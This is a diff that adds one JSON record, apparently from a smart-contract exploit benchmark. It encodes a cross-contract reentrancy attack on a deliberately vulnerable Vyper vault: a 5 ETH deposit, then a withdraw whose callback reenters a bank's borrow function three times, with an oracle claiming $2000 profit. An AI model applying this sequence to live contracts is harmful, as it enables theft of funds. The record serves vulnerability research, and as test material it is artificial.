@@ -1,0 +1,109 @@
+{
+  "schema_version": 1,
+  "action_schema_version": 1,
+  "sample_id": "cross_reentrancy/Vuln_ShareVault.vy",
+  "dataset_version": "rq3-extended-v2",
+  "engine_version": "v2-extended",
+  "mode": "G",
+  "seed": 2,
+  "setup_id": "cross_reentrancy/Vuln_ShareVault.vy",
+  "actions": [
+    {
+      "k": "call",
+      "by": "agent",
+      "fn": {
+        "$fn": {
+          "contract": "target",
+          "signature": "deposit()"
+        }
+      },
+      "args": [],
+      "value": {
+        "$tuple": [
+          "c",
+          {
+            "$int": "5000000000000000000"
+          }
+        ]
+      }
+    },
+    {
+      "k": "reenter",
+      "outer": {
+        "fn": {
+          "$fn": {
+            "contract": "target",
+            "signature": "withdraw(uint256)"
+          }
+        },
+        "args": [
+          {
+            "$view": [
+              "target",
+              {
+                "$bytes": "ce7c2ac2"
+              },
+              "self"
+            ]
+          }
+        ],
+        "value": {
+          "$tuple": [
+            "c",
+            {
+              "$int": "0"
+            }
+          ]
+        }
+      },
+      "inner": {
+        "fn": {
+          "$fn": {
+            "contract": "bank",
+            "signature": "borrow(uint256)"
+          }
+        },
+        "args": [
+          {
+            "$view": [
+              "target",
+              {
+                "$bytes": "87269729"
+              },
+              null
+            ]
+          }
+        ],
+        "value": {
+          "$tuple": [
+            "c",
+            {
+              "$int": "0"
+            }
+          ]
+        }
+      },
+      "times": {
+        "$int": "3"
+      }
+    }
+  ],
+  "oracle_claim": {
+    "oracle": "O1",
+    "profit_usd": 2000.0,
+    "victim_loss_usd": 0.0,
+    "functions": [
+      "deposit",
+      "withdraw"
+    ]
+  },
+  "expected_effect": {
+    "o1": true,
+    "o2": false
+  },
+  "trace": [
+    "agent: target.deposit() value=5e18",
+    "agent: target.withdraw(view:ce7c2ac2(self))  ⟲ khi nhận ETH gọi lại bank.borrow(view:87269729()) ×3"
+  ],
+  "artifact_hash": "568bfc3a0f6cfd6e9e49e44371a0a23957f5e60fac8fd195ca45525c2aa54488"
+}
